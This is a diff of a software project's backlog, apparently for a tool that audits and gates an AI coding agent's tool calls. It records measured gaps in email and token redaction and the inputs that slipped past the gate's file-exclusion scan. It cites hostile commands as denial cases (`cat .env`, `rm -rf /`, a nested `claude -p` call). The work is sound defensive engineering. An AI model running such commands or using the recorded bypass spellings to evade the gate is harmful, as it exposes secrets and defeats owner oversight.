+  - Resolved: 2026-11-26 by AUDIT-NEXT-A: the member's own seq and last own checkpoint, read before the seal, choose "the log could not write its checkpoint; fix the cause (see status.audit), then give the command again" (seq above the checkpoint) or "nothing new since the last filed point" (equal: an own checkpoint is listed only after it is stored); the old text is kept as a defensive fallback, which the independent check found unreachable in production (own seq is never below the last own checkpoint, and with unreadable figures no seal is called). Row, calls and the never-retried rule unchanged. Pinned by tests/an_nothing.rs and tests/aw_round2.rs (red nothing_text_guessed)
+- [x] AUDIT-WIRE (R2-N4 of the lane's second check): N-10 of the first check was not in BACKLOG
+  - Resolved: 2026-11-26 by AUDIT-NEXT-A: recorded under the Notes entry above, and fixed (tests/aw_disk.rs)
+  - M-1 of the independent check of AUDIT-NEXT-A (2026-11-26): AW-7 could still go red through the helper (a quitting daemon's "daemon stopping" error reply counted as an answer). Fixed 2026-11-26 in the fix round: tests/aw_disk.rs asserts a status answer with `"ok": true` before the inbox read; twelve red runs of `seal_error_ends_the_engine`, twelve on that message. Still not covered: a daemon whose engine stops while its process stays, or whose IPC hangs, fails first inside the helper (tests/common/mod.rs, its 60 s line); the helper is a protected file
+- [ ] AUDIT-WIRE doc debt: docs/AUDIT-HOST.md:3-4 still says "nothing depends on it yet (the daemon's wiring is lane L8)"; since AUDIT-WIRE the daemon depends on the audit host (lane AUDIT-WIRE). The file is pinned by crates/coagent-audit-host/tests/notes_docs.rs and left for a lane that owns it
+  - Discovered: 2026-11-26; recorded 2026-11-26 by lane AUDIT-NEXT-A
+- [ ] AUDIT-NEXT-A (m-1 of the lane's independent check): "fix the cause (see status.audit)" points at a `status.audit` that names no cause
+  - Where: crates/coagent-daemon/src/audit.rs, the texts ending "fix the cause (see status.audit), then give the command again" (`T_NOT_SEALED`, `T_NOT_SEALED_REOPEN`, `T_SEGMENT_UNKNOWN`, `T_NOTHING_UNWRITTEN`)
+  - Symptom: after a not-sealed seal (row 13 with `anchors/` 0500, "13 or 14" with `archive/` 0500, the could-not-write `NothingToSeal` with `store/` 0500), `status.audit` shows `state: "on"` and `reason: null`, and `last_seal` repeats the same text: 18 of 18 such replies in the check's grid; no place the owner can see names the cause
+  - Why deferred: a product text; the wording was the lane brief's own proposal, built as proposed; the fix round changed no product byte (the coordinator's ruling). Two fixes named by the check: keep the host's error in `status.audit` after a not-sealed seal (a fixed description and the host's answer, as `reason` does), or drop the pointer ("fix the cause, then give the command again")
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (m-1)
+- [ ] AUDIT-NEXT-A (N-1 of the lane's independent check): two wording points of the `NothingToSeal` texts
+  - Where: crates/coagent-daemon/src/audit.rs `owner_seal_steps` (the choice of `T_NOTHING_NEW`) and the comment above `T_NOTHING` (`:117`)
+  - Symptom: "nothing new since the last filed point" is also given when nothing was ever filed (a seal right after pairing: own seq 0, no checkpoint); the comment says the old text is used "whenever the daemon cannot tell", a case that never produces `NothingToSeal` (the fallback is unreachable in production)
+  - Why deferred: product text and comment; the fix round changed no product byte. The check's fix in words: say "nothing to file yet" for own seq 0 with no checkpoint; describe the fallback as defensive
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (N-1)
+- [ ] AUDIT-NEXT-A (N-2 of the lane's independent check): "end it and pair again to keep one" holds only once the cause is fixed
+  - Where: crates/coagent-daemon/src/audit.rs `T_CREATION_FAILED`
+  - Symptom: measured both ways by the check: with the cause still there, pairing again fails the same way with the same sentence; with it removed, a log is created and a seal lands. The reason before the sentence does name the cause
+  - Why deferred: product text; the fix round changed no product byte. Fix in words: "fix the cause, then end it and pair again to keep one"
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (N-2)
+- [ ] AUDIT-NEXT-A (N-3 of the lane's independent check): with no host, `owner_seal`'s `seal_once` answers `Closed` and one call is counted
+  - Where: crates/coagent-daemon/src/audit.rs `owner_seal` (the `None` arm of `seal_once`, `:938`)
+  - Symptom: if reached, the reply would say `calls: 1` with no seal made; unreachable as wired (`seal_once` runs only after a figures read succeeded on a present host)
+  - Why deferred: unreachable, not a finding (the coordinator's ruling); for a later lane: answer it without counting a call
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (N-3)
+- [ ] AUDIT-NEXT-A (N-5 of the lane's independent check): no test of the lane reaches the `AuditHost::create` failure branch
+  - Where: crates/coagent-daemon/src/audit.rs `created` (`Err` of `AuditHost::create`); tests/an_create.rs reaches only the `ensure_dir` refusal
+  - Symptom: the branch is untested by the lane; the check reached it with an immutable `audit/` folder and it behaved as built (the creation's reason plus the sentence, every time)
+  - Why deferred: the fix round changed only the one test line it was given (the coordinator's ruling); a later lane can add the case
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (N-5)
+- [ ] AUDIT-NEXT-A (N-9 of the lane's independent check, older behaviour): after a restart the restore reason replaces the creation's cause
+  - Where: crates/coagent-daemon/src/audit.rs `restored` → `open_now` (`NotCreated`)
+  - Symptom: a session whose log failed at creation, after a daemon restart, reports "this session's log is missing or empty; it is never created again for a session that existed", without the creation's real cause and without a "what to do" sentence
+  - Why deferred: base behaviour, kept as the lane brief required; a later lane may add the sentence there too
+  - Discovered: 2026-11-26 by the independent check of AUDIT-NEXT-A (N-9)
+- [ ] A preview or summary received from a peer is stored as the peer wrote it: an email address its build did not mask stays in this member's log
+  - Where: crates/coagent-audit/src/received.rs (`tier_ok`: a peer's tier bodies are checked against their commitments and for size only)
+  - Symptom: a peer on a build without the email rule, or a hostile one, sends previews holding addresses; they are stored, exported and verified unchanged
+  - Why deferred: the body is committed under the author's signature, so a receiver cannot re-mask it without breaking the commitment; the coordinator's ruling: recorded, nothing built. The owner will be told
+  - Discovered: 2026-11-26 while adding the email rule (the owner's ruling)
+- [ ] The comment of `REDACT_WINDOW_BYTES` is false: a word cut by the 64 KiB window end can reach a preview unmasked
+  - Where: crates/coagent-audit/src/redact.rs, the comment of `REDACT_WINDOW_BYTES` ("every byte that can reach a preview is redacted with its full context") and `preview`
+  - Symptom: masks shrink the text (a long masked run becomes `[REDACTED]`), so text cut by the window reaches the preview; measured: 65,522 bytes of `a1a1…`, then ` alice@example.com tail` (65,545 bytes) gives the preview `[REDACTED] alice@example`; the same holds for every rule (a token cut by the window can fall below its minimum length). Not reachable through the daemon (a send is at most 16 KiB); reachable through the library (`EventInput.full` has no size bound)
+  - Why deferred: a change to `preview` for every rule on inputs over 65,536 bytes is its own piece of work (the coordinator's ruling); the comment is left as it is until then
+  - Discovered: 2026-11-26 while adding the email rule (the owner's ruling)
+  - 2026-11-26 (correction): "the same holds for every rule" above is wider than measured: a scheme-word rule (`Bearer <token>`) still masks after the window cut; hex and prefix tokens leak as described (measured: 65,522 bytes of `a1a1…`, then ` Bearer Zm9v…` gives `[REDACTED] Bearer [REDACTED]`; then a 32-digit hex run gives `[REDACTED] 9f86d081884c7`; then a `ghp_` token gives `[REDACTED] ghp_16C7e42F2`)
+- [ ] Email addresses the new rule does not catch
+  - Where: crates/coagent-audit/src/redact.rs `patterns::emails` (its doc comment lists them)
+  - Symptom: kept in a preview: a quoted local part (`"john doe"@example.com`); any address with a non-ASCII byte (`alice@bücher.example` keeps `alice@b`); `%40`, `&#64;`, `alice at example dot com`; an address split across lines or by spaces; a single-label or numeric domain (`a@localhost`, `a@[192.0.2.1]`); an address followed directly by more domain characters that make its last label something other than letters; an address cut by the 64 KiB window end; an address inside a `scheme://` token (`https://user@host.example/`, masked by neither rule); an scp or ssh target (`user@host.example.com:/path` keeps its user name)
+  - 2026-11-26 (correction): the non-ASCII example above is wrong: a non-ASCII byte in the domain keeps the address whole (`alice@bücher.example` is kept); in the local part or a later label the address is masked only in part (measured: `jörg@example.com` gives `jö[REDACTED]`, `alice@mail.exämple.test` gives `[REDACTED]ämple.test`)
+  - 2026-11-26 (the coordinator's ruling): three of the misses above are now masked, and the two exclusions read: only an `@` in the user-info part of a `scheme://` token (from the `://` to the first `/`, `?` or `#` of the token) is left to the URL rule, so an address in a link's path, query or fragment is masked (`https://user@host.example/` is still masked by neither rule); an address followed by `:` is kept only when the text after the `:`, to the end of its token, starts with `/` or `~`, holds a `/`, or ends `.git` (an scp target with a path is not masked; `<address>:<port>` and an scp target with a bare file name now are); an address with more domain characters glued after it has the longest prefix of the run that passes the domain test masked. On the independent check's corpus the addresses left visible in a preview fall from 1,294 to 140 in its placements (50 glued to a following link, 50 followed by `:` and a link, 40 cut by the window end) and from 1,679 to 80 in its glued corpus (all glued to a following link)
+  - 2026-11-27 (the coordinator's ruling): both exclusions are narrowed again. An `@` is left to the URL rule only in the user-info part of a `scheme://` token whose `://` follows an ASCII letter, digit, `+`, `.` or `-`: from the `://` to the first `/`, `?`, `#`, `,`, `;`, `)`, `]`, `}`, `|`, `&`, `(`, `[`, `{` or byte 0x0B of the token, or the token's end (the line above leaves out "or the token's end"); so an address joined to a link with no path (`https://x.example.com,a@b.example`, `see ://a@b.example`) is masked, and a password or user name holding one of those bytes hides the link's host as an address. An address followed by `:` is kept only when the test of the line above keeps it AND the text after the `:` starts with `/` or `~`, or the local part is `git`, or that token ends `.git`; so a relative scp or rsync target of a user other than `git` (`deploy@host.example.com:backup/`), an rsync module and a Windows target are now masked, accepted over-masking: no test of the token can tell `host:rel/path` from an address followed by a path-led subject. On the independent check's corpus, the addresses left visible in links with no path fall from 798 to 0 and those before a colon with a later `/` from 1,312 to 0; those kept by a leading `/` or `~` or a `.git` token remain
+  - 2026-11-28 (the coordinator's ruling): a link's user-info part now also ends at a `.` and at a byte outside RFC 3986 user-info (`\`, `^`, a control byte 0x00 to 0x1F or 0x7F), so an address joined to a link with no path after a dotted host (`https://x.example.com=a@b.example`) or by one of those bytes (`http://localhost^a@b.example`, a JSON `\n`) is masked. The line above's "a password or user name holding one of those bytes hides the link's host as an address" holds when the bytes just before the `@` read as a local part (a run of ASCII letters, digits and `.`, `_`, `%`, `+`, `-` that is not dots alone): `https://bob:p,w@host.example.com/r` gives `https://[REDACTED]/r`, `https://bob:pw,@host.example.com/r` gives `https://[REDACTED]@host.example.com/r`; a dot, `\`, `^` or control byte in the user name or password now hides the host too (`https://first.last@git.example.com/r` gives `https://[REDACTED]/r`). Still readable: after a link whose host has no dot, an address whose local part has no dot joined to it by `=`, `~`, `!`, `$`, `*`, `+`, `-`, `_`, `%`, `:`, an earlier `@` or nothing (`http://localhost=alice@example.org`); a link whose user name has no dot and whose user and host read as an address (`https://alice@example.org`). On the independent check's corpus the addresses left visible fall from 9,827 to 2,067, and those shown only by their domain from 2,648 to 40
+  - 2026-11-30 (the owner's ruling (CLARIFICATIONS C-29): copy targets and prompts blanked, git remotes kept): an address followed by `:` is kept only when the earlier test keeps it AND its user, after its leading `.` are trimmed, is exactly `git`; so a copy target (`scp notes.txt [REDACTED]:/srv/notes/`), a prompt with a full host name (`[REDACTED]:~/src$`), a subject or an access-log field led by `/`, `~` alone, an address glued to a following link (`a@b.examplehttps://x.example/p` gives `[REDACTED]://x.example/p`) and, by the coordinator's ruling, a token of another user ending `.git` (`[REDACTED]:notes.git`) are masked, the user and the host together. A prompt whose host has no dot (`alice@laptop:~/src$`) is not an address and stays readable, and so does a link's own user name. On the third check's corpus the addresses left visible fall from 2,107 to 1,149 (558 followed by `:` and `/`, 240 by `:` and `~`, 160 by another user's `.git` token); over 233,921 inputs of ten corpora the old and new redactor differ on 11,657, each where an address the old colon test kept by a removed clause is now masked (0 unattributed), and none shows a byte the old redactor masked
+  - 2026-11-30 (correction, the coordinator's ruling): the Symptom line's "an scp or ssh target (`user@host.example.com:/path` keeps its user name)" and the "Why deferred" line's "scp targets not masked" no longer hold: by the owner's ruling (CLARIFICATIONS C-29) an scp target is masked unless its user is exactly `git` (`scp notes.txt [REDACTED]:/srv/notes/`)
+  - 2026-11-30 (correction, the coordinator's ruling): the two indented lines dated 2026-11-29 at the end of this file, which begin "the 2026-11-28 line above keeps" and "the 2026-11-28 line above says a dot", belong to this entry; they were appended at the end of the file after another lane's entry and read there as part of it.
+  - 2026-11-30 (record only, the coordinator's ruling): the code keeps every `%` in a link's user-info part, which RFC 3986 allows only before two hex digits (`http://localhost=al%zzice@example.org` is kept, as before, measured)
+  - 2026-11-30 (correction, the coordinator's ruling): the subject of the commit that pinned "the email rule's trailing-dot git user, the control-byte range and the kept dotless-host joins" says "the control-byte range"; that commit pinned the four boundary samples of it (0x02, 0x08, 0x0E, 0x1F); every control byte a link token can hold now has its own sample
+  - 2026-11-30 (correction, the coordinator's ruling): the line above that says "an scp target is masked unless its user is exactly `git`" holds, outside a link's user-info part, for a target with a path whose user and host the rule reads as an address (`alice@laptop:/srv/x` is not one and stays readable); also outside a link's user-info part, an address of the user `git` before a `:` whose text, to the end of its token, has no `/`, no leading `~` and no `.git` end is masked too (`git@example.org:fix the build` gives `[REDACTED]:fix the build`)
+  - 2026-11-30 (correction, the coordinator's ruling): the 2026-11-30 line that names "the two indented lines dated 2026-11-29 at the end of this file" finds them by their first words; they are no longer the last lines of the file: one correction line sits between them, and other entries follow them
+  - 2026-11-30 (correction, the coordinator's ruling): the 2026-11-30 line that says "an address glued to a following link (`a@b.examplehttps://x.example/p` gives `[REDACTED]://x.example/p`)" lists that form among the masked ones; outside a link's user-info part that holds for an address of a user other than `git`; an address of the user `git` glued to a following link is kept when the link's whole scheme word reads as part of its domain, because the text after the link's `:` then holds a `/` (`git@b.examplehttps://x.example/p` gives `git@b.examplehttps://x.example/p`); `docs/AUDIT.md` and a doc comment of `crates/coagent-audit/tests/ae5_email.rs` carry the same short form, left for a later lane
+  - 2026-11-26 (record only, the coordinator's ruling): invisible characters that `strip_format_chars` does not remove (U+2066 to U+2069, U+FE0F, U+034F) count as non-ASCII bytes: before the `@` or in the domain they keep an address whole while it looks whole to a reader; adding them to `is_format_char` would change what every rule matches, so it is not done here
+  - Why deferred: the coordinator's ruling on the grammar (ASCII, dotted domain, URL tokens left to the URL rule, scp targets not masked)
+  - 2026-11-27 (correction, the coordinator's ruling): the "Why deferred" line above names the exclusions as first written; they were narrowed twice since (the dated lines above it); the email rule's doc comment holds the current grammar
+  - Discovered: 2026-11-26 while adding the email rule (the owner's ruling)
+- [x] coagent-policy (POLICY-B; the POLICY-WORDS check's m-1, n-1, n-3; corrects the POLICY-WORDS entry above, which stays as it is)
+  - Where: the POLICY-WORDS entry above (its Symptom: the (n-1) part and the clause in its (m-1) part); crates/coagent-policy/tests/t28_at_names.rs (the comment above the three `PowerShell` rows, corrected); crates/coagent-policy/src/engine.rs steps [7b] (the owner's exact-command list) and [7d] (not changed)
+  - Symptom: (n-1) "a `PowerShell` command is never run unasked under the owner's ALLOW or allowed in both-agree … it asks unless a refused class, a named excluded file or a hard deny refuses or denies it" reads: a `PowerShell` command is not run unasked by the owner's ALLOW or the both-agree view (step [7d] lets a terminal command through for the `Bash` tool alone; measured on 30 unlisted `PowerShell` calls, 28 command texts, two of them also from the home folder, each with nothing, `**/.env*` and `**/secret/**` excluded: no call runs unasked under `Allowed` or is allowed in the both-agree view), unless the owner put it on his own exact-command list (step [7b] allows a listed `Bash` or `PowerShell` command with no mode, with `StillAsk`, with `Allowed` and in the both-agree view: `PowerShell` `npm test` and `Remove-Item README.md` on the list answer "allowed by the owner's command list" in those four settings, with each of the three exclusion lists; the same two texts listed for `Bash` and sent through `PowerShell` ask in all four); otherwise it asks, unless it is too large (a 200-word `echo` through `PowerShell`: denied as too large in all four settings, listed or not), or a refused class, a named excluded file or a hard deny refuses or denies it (`cat .env`: denied with `**/.env*`; `claude -p hi`: refused; `rm -rf /`: hard-denied). (m-1, n-3) the clause "terminal commands stay unasked on allow by the owner's ruling" reads "the `Bash` tool's terminal commands stay unasked on allow, by the owner's ruling" (through `Bash`, `npm test` and `Remove-Item README.md` unlisted: asked with no mode and with `StillAsk`, run unasked under `Allowed`, allowed in the both-agree view)
+  - Discovered: 2026-11-26 by the independent check of POLICY-WORDS (m-1, n-1, n-3); measured again and recorded 2026-11-26 in POLICY-B (every figure above at the base `5cab5e4`, the test fixtures under `/private/tmp` and on the project volume alike)
+- [x] coagent-policy (POLICY-B; the POLICY-WORDS check's n-5, n-7; the POLICY-NEXT item 1 and POLICY-AT item 2 entries above, which stay as they are): the card those two entries call open is answered
+  - Where: the POLICY-NEXT item 1 entry above (its Why deferred: "is asked of him on the card … (open)") and the POLICY-AT item 2 entry above (its Why deferred: "whether option a of the owner's open card … stands is still asked of him"); docs/POLICY.md §5 (the switch-screen paragraph) and §11 "Known limits for the switch screen" (corrected there); crates/coagent-policy/tests/t25_owner_allow.rs (the doc comment above `switch_screen_limits_are_measured` and two pinned phrases)
+  - Symptom: the owner answered a (his ruling: it stands; the screen says all four), so "still asked of him" in both entries is answered: option a is the owner's choice, no longer the default meanwhile; option b (terminal commands ask while a list exists) is not built. In §11 three older sentences were wider than measured and now say what was measured at the base `5cab5e4`: "unasked" also holds, for `Bash`, in the both-agree view, and for a command on the owner's exact-command list through `Bash` or `PowerShell` in all four settings unless it is too large; the relative or empty working folder is refused in the owner's ALLOW (both positions), while in the both-agree view `Bash` `npm test` from a relative working folder is allowed and from an empty one refused; the backslash spelling `C:\tools\claude.exe -p hi` is refused through `PowerShell` and a `command` field on an untaught tool in the owner's ALLOW (both positions) and asks in the both-agree view
+  - Discovered: 2026-11-26 by the independent check of POLICY-WORDS (n-5, n-7); measured and recorded 2026-11-26 in POLICY-B (the test fixtures under `/private/tmp` and on the project volume alike)
+- [ ] repository (pre-publication sweep; the owner's ruling on the coordinator's card about the old remote branch `measure-2`: it stays): before the repository is ever made public, the sweep for names and machine paths must cover every branch and all history, not main's tip alone; it is told of the remote branch `measure-2` (one saved log file on it holds a folder path of the build machine) and of the 90 committed files of earlier spike captures on main (B16, G1, G2, U1, U2, U4, U5, U6, U8, U9) in which the second independent check of MEASURE-2 counted the same two folder names as path parts (its Note N-10); deferred because the repository is private (recorded 2026-11-26 in POLICY-B)
+- [x] coagent-policy (POLICY-B item E-1, the owner's ruling "Check the whole visible part"; closes the POLICY-AT ruling R-2 entry above, which stays as it is): free text is checked over the whole window, not cut at 161 pieces
+  - Where: crates/coagent-policy/src/action.rs (the free-text loop: scan A as before, then scan B, `MAX_FREE_WORK`); crates/coagent-policy/src/shell/mod.rs (`scan_free_text`, `blank_json_escapes`, `piece_work`; `scan_execute` unchanged); docs/POLICY.md §8 (the bounds row); pinned by `t29_free_text` and `t28::free_text_after_at_never_pushes_a_name_out`
+  - Symptom (fixed): the base's scan of a free text stopped at 161 pieces, so with `**/.env*` excluded a `WebSearch` query of 160 distinct words then `.env` was not checked (an `Agent` prompt after 157). Now a second scan (B) reads the same first 1 200 characters as words split at blanks (a JSON escape read as a blank) and its pieces are checked after the base's: measured, `w<i>` words then `.env` are denied as excluded for every n whose `.env` ends inside the first 1 000 characters of the field (`WebSearch`, the untaught tool's raw input and an MCP tool's input up to n = 219, `Agent` up to 215; words `k<i>=v<i>`, `k<i>:v<i>`, `a<i>,b<i>` up to 120 and 118), in all four columns. Text after the first 1 200 characters of a field is still not checked against the exclusions (the coordinator's ruling: unchanged and written down). A window over scan B's bound (1 024 pieces or 8 000 units of work, 16 per piece plus one per path component, summed over the call) is denied as too large; measured on 19 ordinary texts through `WebSearch`, `Agent`, an MCP tool and an untaught tool (the largest B work 1 294), none is over it
+  - Discovered: 2026-11-26 during POLICY-AT (R-2's counting row); fixed 2026-11-26 in POLICY-B
+- [x] coagent-policy (POLICY-B item E-2, the owner's ruling "Check the text; the card stays as it is"; closes the POLICY-AT check's n-10, recorded in the POLICY-AT fix round 1 entry above, which stays as it is): a web fetch's prompt is checked against the exclusions
+  - Where: crates/coagent-policy/src/action.rs (the prompt given to scan B; no target added, so the card is unchanged); docs/POLICY.md §3 (the `WebFetch` row); pinned by `t29::web_fetch_prompt_is_checked` and the five-tool properties of `t29`
+  - Symptom (fixed): with `**/.env*` excluded, `WebFetch {"url":"https://example.com/","prompt":".env"}` asked at T2 and ran unasked under the owner's ALLOW and in the both-agree view; now it is denied as excluded in all four columns (measured: `.env`, `summarise the file .env for me`, a name after a line break, `read secret/plan.txt` with `<ws>/secret/**`, a prompt that is an object or an array), as a search naming the file is. The card still shows the URL alone where the call is not denied. Only the prompt's first 1 200 characters are read (the coordinator's ruling): a name after them is not checked (measured: 1 200 characters then `.env` asks at T2 as before)
+  - Discovered: 2026-11-26 by the independent check of POLICY-AT (n-10); fixed 2026-11-26 in POLICY-B
+- [x] coagent-policy (POLICY-B item E-3, the coordinator's ruling 1: built because the base missed it): a name written right after a line break, a tab or another JSON escape in a free text is checked
+  - Where: crates/coagent-policy/src/shell/mod.rs (`blank_json_escapes`, scan B's first step) and crates/coagent-policy/src/action.rs (`ESCAPES_BLANKED`); pinned by `t29::json_escaped_names_are_checked` and the window property of `t29`
+  - Symptom (fixed): free text is scanned in its canonical JSON form, where a line break is the two characters `\` `n`, and the base's scan drops the `\`, so `see` + line break + `.env` read as `seen.env`: with `**/.env*` excluded, the six escapes (line break, tab, carriage return, backspace, form feed, `\u0001`) right before `.env` were not checked through `Agent`, `WebSearch`, an MCP tool or an untaught tool (measured at the base, both fixture places). Scan B reads every JSON escape as a blank: each of the six is now denied as excluded in all four columns through those four tools and a web fetch's prompt (the quote and backslash spellings were already checked and still are)
+  - Discovered: 2026-11-26, the brief's reading, measured in POLICY-B (P-0 (3)); fixed 2026-11-26 in POLICY-B
+- [x] coagent-policy (POLICY-B, the coordinator's ruling on Q6): scan B's work measure counts characters too, and the built texts its bound now refuses are listed
+  - Where: crates/coagent-policy/src/shell/mod.rs (`piece_work`, `WORK_CHARS`); crates/coagent-policy/src/action.rs (`MAX_FREE_WORK`'s comment); docs/POLICY.md §8 (the bounds row lists them)
+  - Symptom (fixed): with scan B's work counted as 16 per piece plus one per path component, a 1 300-character word of letters joined by `@` gave 436 pieces of about 440 characters and one component each (7 293 to 7 412 units, under the bound of 8 000) and decided up to 150 ms slower than at the base (default exclusions, four columns, debug). The measure now adds one unit per 8 characters other than `/` and `\`: that word gives 30 084 to 55 050 units and is denied as too large; measured at the head against the base over 265 rows and two exclusion lists, no window is slower than at the base by more than 60 ms (the largest increase 36.4 ms, a web fetch prompt of `k<i>=v<i>` words, which stays admitted). Built texts the base answered (asked, or ran unasked under the owner's ALLOW) and the bound now denies as too large, measured, units through `WebSearch`: the `@`-joined word (31 065), words `x<i>{a,b,c,d,e,f,g,h}` (8 999), the option words `-/a/a/…` (114 156), `-////…` (16 482), `-~~~~…` (83 451), `-/~@a…` (137 638) and two of them (76 264), a word of `@` (83 575), `@a/@a/…` (39 525), words `-/a<i>/b/c{1,…,8}` (15 809), `-/a/a/…` over half and over 0.7 of the window (13 812, 43 017), `-{1,…,8}////…` (16 480), `-/@a…{1,…,8}` (2 745 198), `-/~@a…` with a `$'…'` copy (59 040). Every ordinary text measured is admitted: 23 kinds through five tools (prose, code, listings, transcripts, JSON with nested objects, CSS and shell brace blocks, shell brace expansions, mail addresses with `@` mentions, web addresses, stack traces, tables, bullet lists, a diff), the largest at 2 406 units (a web fetch prompt of about 200 distinct words), the brace and `@` texts at most 1 873
+  - Discovered: 2026-11-26 in POLICY-B (the head-against-base table of the coordinator's addendum 3); fixed 2026-11-26 in POLICY-B
+- [ ] coagent-policy (POLICY-B records, the coordinator's rulings; open, for a lane that owns the engine's per-piece check and its deny text): four measured costs and words this lane does not change
+  - Where: crates/coagent-policy/src/engine.rs (the per-piece check of `assess`; the `TooLargeToCheck` text); crates/coagent-policy/tests/t14_gate_return.rs, t17_addendum5.rs (not changed)
+  - Symptom (each measured in POLICY-B, debug build, smallest of five): (i) at the base one `decide` of a 1 200-character free text of the shape `-/a/a/…` (a `WebSearch` query) takes 58.6 ms with `**/.env*` and 51.5 ms with nothing excluded, over the 50 ms that `t14::m6_worst_inputs_at_the_bounds_decide_in_under_50ms` asserts for its own inputs (it does not cover this shape); at the head that window is denied as too large, but a built window that scan B admits, `- ` followed by one word `/a/a/…` of 50 components repeated, still takes about 117 ms per `decide` with the default exclusions, as at the base; (ii) the too-large deny's closing words, "split it into smaller commands, each shown to the owner in full", are also shown when a text (a prompt, a query, a tool's input) is denied as too large, where they do not fit; (iii) 64 KiB of `@x ` through an untaught tool's `command` field takes 272.2 ms at the base and 276.0 ms at the head over the four columns, over the 250 ms `t17` asserts for its own 64 KiB shapes (it does not cover this one; the same text as an `Agent` prompt: 42.4 and 43.7 ms); (iv) scan A, unchanged by this lane, takes up to 468.7 ms at the base and 472.9 ms at the head over the four columns with the default exclusions (265 to 267 ms with `**/.env*`) on a built 1 200-character free text whose scan B work is small (the `- ` + repeated `/a/a/…` word above; 438 to 441 ms for `- /a/a/a/a` repeated)
+  - Why deferred: `src/engine.rs` was outside this lane (the coordinator's brief); the deny text lives there
+  - Discovered: 2026-11-26 during POLICY-B (P-0 (4) and the head-against-base tables)
+- Correction (POLICY-B fix round, 2026-11-27): in the E-1 entry above, "checked over the whole window" holds for a name written as a word of its own; a name glued to other punctuation or inside Chinese or Japanese text without blanks is not checked, as at the base (the bounds row of docs/POLICY.md §8 lists the spellings).
+- Correction (POLICY-B fix round, 2026-11-27): commands run through the terminal tools (`Bash`, `PowerShell`, `Monitor`) answer exactly as at the base `5cab5e4` (measured by the independent check of POLICY-B: 0 differences over its command rows); a tool the gate is not taught, an `mcp__` tool, `Agent`, `Task` or `ExitWorktree` that carries a `command` field together with other text is decided as a terminal command and may now be denied when that other text names a file on the exclusion list (stricter).
+- Correction (POLICY-B fix round, 2026-11-27): the measure and the figures in the E-1 entry above (16 per piece plus one per path component; 19 ordinary texts, the largest 1 294) are superseded: see the measure entry below.
+- [ ] coagent-policy (POLICY-B fix round; for a later lane): three notes of the independent check of POLICY-B, recorded, not built
+  - Where: crates/coagent-policy/red-controls.sh:113 (n-1); crates/coagent-policy/src/engine.rs:242-243 (n-2); crates/coagent-policy/src/shell/mod.rs `blank_json_escapes` with crates/coagent-policy/src/action.rs (the URL window passed with the escapes blanked) (n-5)
+  - Symptom: (n-1) the red script prints `printf: write error: Broken pipe` once (`printf '%s\n' "$out" | grep -q …` closes the pipe early on a large output; the row is still judged). (n-2) a text denied as too large is told to "split it into smaller commands". (n-5) a raw `\` in a URL, which is not JSON, is read as a JSON escape, so `https://example.com/x\.env` reads `x env` and is not checked (old at the base and the head; no answer looser)
+  - Why deferred: (n-1) the fix is in the script's logic; this lane owns only new rows of the script. (n-2) the text lives in `src/engine.rs`, outside the lane; already open in the POLICY-B records entry (ii). (n-5) the fix changes how every URL window is read (web fetch URLs, `Monitor` `ws.url`), which no ruling of this lane asks for
+  - Discovered: 2026-11-27 by the independent check of POLICY-B (n-1, n-2, n-5); recorded 2026-11-27 in the POLICY-B fix round
+- [x] coagent-policy (POLICY-B fix round, item M-1 of the independent check of POLICY-B; the owner's ruling below): a web fetch instruction that is a long list of distinct short words is checked, not refused as too large
+  - Where: crates/coagent-policy/src/shell/mod.rs (`piece_work`, `SHORT_CHARS`, `SHORT_WORK`); crates/coagent-policy/src/action.rs (`MAX_FREE_WORK`'s comment); docs/POLICY.md §8 (the bounds row); pinned by `t29::short_word_list_is_admitted` (red control `red_fetch_list_refused`)
+  - Symptom (fixed): the coordinator's ruling set scan B's work bound at 8 000 units (16 per piece and more); a web fetch prompt, which scan B alone reads, of 471 or more distinct one-character words between blanks (CJK characters, kana, emoji) passed it and was denied as too large, where the base asked. A short word (at most two characters, none of `.`, `/`, `\`) now weighs 6 units; it is still collected, pushed and checked, so such a list is bounded by the 1 024 pieces (1 024 × 6 = 6 144 is under 8 000). Measured: 650 distinct CJK characters between blanks are admitted through five tools at 2 587 to 3 600 units (3 600 as a web fetch prompt), with ` .env ` placed late denied as excluded in all four columns, and `x` with `**/x` placed late too; every ordinary text measured (the independent check's ordinary corpus and this lane's 23 kinds, five tools) is admitted, the largest at 4 371 (a diff removing deep paths, as a web fetch prompt); the fifteen built families of §8 stay denied as too large; with 8 characters instead of 2 the brace-group family was admitted, so 2 was chosen
+  - Discovered: 2026-11-27 by the independent check of POLICY-B (M-1); fixed 2026-11-27 in the POLICY-B fix round
+- The owner's ruling (2026-11-27): a web fetch instruction that is a long list of distinct short words is not refused as too large; it is checked.
+- [ ] coagent-policy (POLICY-B fix round, the check's finding m-4; for a lane that owns the engine's per-piece check): a call's checked pieces are bounded by count, not by time, and their cost grows with the owner's exclusion list
+  - Where: crates/coagent-policy/src/engine.rs (the per-piece check of `assess`); crates/coagent-policy/src/action.rs (`MAX_FREE_PIECES`)
+  - Symptom (measured, release build, against the base `5cab5e4`, smallest of five): one call can have at most 161 scan A pieces per window plus 1 024 scan B pieces checked; built shapes near that count decide slower than at the base: a web fetch with 600 distinct CJK characters in the URL and 600 others in the prompt +27.8 ms with the default list, +8.1 ms with `**/.env*`, +73.1 ms with a list of the default and 32 more patterns; a built shape at the counts (161 scan A and 1 024 scan B pieces, 6 159 units) +30.1 / +8.7 / +77.9 ms. The increase is bounded by the piece counts and grows with the list's length
+  - Why deferred: the per-piece check is in `src/engine.rs`, outside this lane (the check's ruling row R-4)
+  - Discovered: 2026-11-27 by the independent check of POLICY-B (m-4); recorded 2026-11-27 in the POLICY-B fix round
